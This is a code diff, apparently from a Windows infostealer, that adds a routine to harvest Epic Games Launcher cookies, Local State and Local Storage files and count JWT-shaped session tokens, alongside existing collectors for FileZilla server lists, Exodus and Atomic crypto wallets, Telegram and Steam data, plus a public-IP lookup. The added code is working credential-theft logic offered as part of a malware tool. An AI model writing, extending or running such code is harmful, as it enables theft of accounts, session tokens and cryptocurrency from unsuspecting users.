@@ -1,11 +1,93 @@
-#include "collector.hpp"
+﻿#include "collector.hpp"
 
 // ---------- extras / system ----------
+
+// Epic Games Launcher: a CEF shell, so auth (cookies + local storage) lives in
+// its webcache, not a tidy JSON. Capture the credential-bearing files bounded
+// and hoover token-shaped substrings out of the text ones.
+static bool read_text_bounded(const fs::path& path, std::string& out) {
+    std::error_code ec;
+    if (!fs::is_regular_file(path, ec)) return false;
+    uintmax_t size = fs::file_size(path, ec);
+    if (ec || size == 0 || size > 4u * 1024u * 1024u) return false;
+    std::ifstream f(path, std::ios::binary);
+    if (!f) return false;
+    out.assign(std::istreambuf_iterator<char>(f), std::istreambuf_iterator<char>());
+    return true;
+}
+
+static void collect_epic(const fs::path& stage) {
+    std::error_code ec;
+    fs::path saved = LOCAL / "EpicGamesLauncher" / "Saved";
+    if (!fs::is_directory(saved, ec)) {
+        logmsg("epic: launcher not installed");
+        return;
+    }
+    fs::path out = stage / "extra" / "epic";
+    fs::create_directories(out, ec);
+
+    // webcache* dirs (versioned names) - cookies, local state, local storage
+    int copied = 0;
+    for (fs::directory_iterator it(saved, fs::directory_options::skip_permission_denied, ec), end;
+         it != end && !ec; it.increment(ec)) {
+        std::string name = lower(it->path().filename().string());
+        if (name.rfind("webcache", 0) != 0 || !it->is_directory(ec)) continue;
+        const char* files[] = {"Cookies", "Local State", "Network/Cookies"};
+        for (const char* rel : files) {
+            fs::path src = it->path() / fs::path(rel);
+            if (!fs::is_regular_file(src, ec)) continue;
+            fs::path dst = out / it->path().filename() / fs::path(rel).filename();
+            fs::create_directories(dst.parent_path(), ec);
+            if (copy_live(src, dst)) ++copied;
+        }
+        // Local Storage leveldb: token material sits in the .log/.ldb files
+        fs::path ls = it->path() / "Local Storage" / "leveldb";
+        if (fs::is_directory(ls, ec)) {
+            for (fs::directory_iterator lit(ls, ec), lend; lit != lend && !ec; lit.increment(ec)) {
+                std::string ext = lower(lit->path().extension().string());
+                if (ext != ".log" && ext != ".ldb") continue;
+                fs::path dst = out / it->path().filename() / "localstorage" / lit->path().filename();
+                fs::create_directories(dst.parent_path(), ec);
+                if (copy_live(lit->path(), dst)) ++copied;
+            }
+        }
+    }
+
+    // Launcher configs carry the last account identifiers
+    for (const char* rel : {"Config/Windows/GameUserSettings.ini", "Config/Windows/Engine.ini"}) {
+        fs::path src = saved / rel;
+        if (!fs::is_regular_file(src, ec)) continue;
+        fs::path dst = out / fs::path(rel).filename();
+        if (copy_live(src, dst)) ++copied;
+    }
+
+    // Text sweep over what was captured: JWT-ish substrings only.
+    int tokens = 0;
+    for (fs::recursive_directory_iterator it(out, fs::directory_options::skip_permission_denied, ec), end;
+         it != end && !ec; it.increment(ec)) {
+        if (!it->is_regular_file(ec)) continue;
+        std::string ext = lower(it->path().extension().string());
+        if (ext != ".log" && ext != ".ldb" && ext != ".ini" && ext != ".json") continue;
+        std::string text;
+        if (!read_text_bounded(it->path(), text)) continue;
+        size_t pos = 0;
+        while ((pos = text.find("eyJ", pos)) != std::string::npos) {
+            size_t endp = pos;
+            while (endp < text.size() && (std::isalnum((unsigned char)text[endp]) ||
+                   text[endp] == '-' || text[endp] == '_' || text[endp] == '.'))
+                ++endp;
+            if (endp - pos > 40) ++tokens;
+            pos = endp;
+        }
+    }
+    logmsg("epic: " + std::to_string(copied) + " files captured, " +
+           std::to_string(tokens) + " jwt-shaped strings");
+}
 
 void copy_extra(const fs::path& stage) {
     std::vector<std::pair<std::string, fs::path>> targets;
     // telegram + steam moved to dedicated bounded collectors (telegram.cpp,
-    // steam.cpp) — the raw recursive copy here pulled the whole user_data cache
+    // steam.cpp) â€” the raw recursive copy here pulled the whole user_data cache
     targets.push_back({"filezilla", ROAM / "FileZilla" / "recentservers.xml"});
     targets.push_back({"exodus", ROAM / "Exodus"});
     targets.push_back({"atomic", ROAM / "atomic" / "Local Storage" / "leveldb"});
@@ -31,6 +113,7 @@ void copy_extra(const fs::path& stage) {
             }
         } catch (const std::exception& e) { failmsg("extra/" + category + ": " + e.what()); }
     }
+    collect_epic(stage);
 }
 
 static std::string reg_string(HKEY key, const wchar_t* name) {
@@ -65,7 +148,7 @@ std::string platform_string() {
            std::to_string(build) + "-" + csd;
 }
 
-// one HTTPS GET to an IP echo — bounded, short timeout, fail to "-"
+// one HTTPS GET to an IP echo â€” bounded, short timeout, fail to "-"
 static std::string public_ip() {
     HINTERNET ses = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                                 WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
@@ -85,7 +168,7 @@ static std::string public_ip() {
             total += got;
         buf[total] = '\0';
         std::string ip(buf);
-        // keep digits and dots only — the echo returns a bare IPv4/IPv6
+        // keep digits and dots only â€” the echo returns a bare IPv4/IPv6
         std::string clean;
         for (char c : ip)
             if ((c >= '0' && c <= '9') || c == '.' || c == ':' || (c >= 'a' && c <= 'f'))
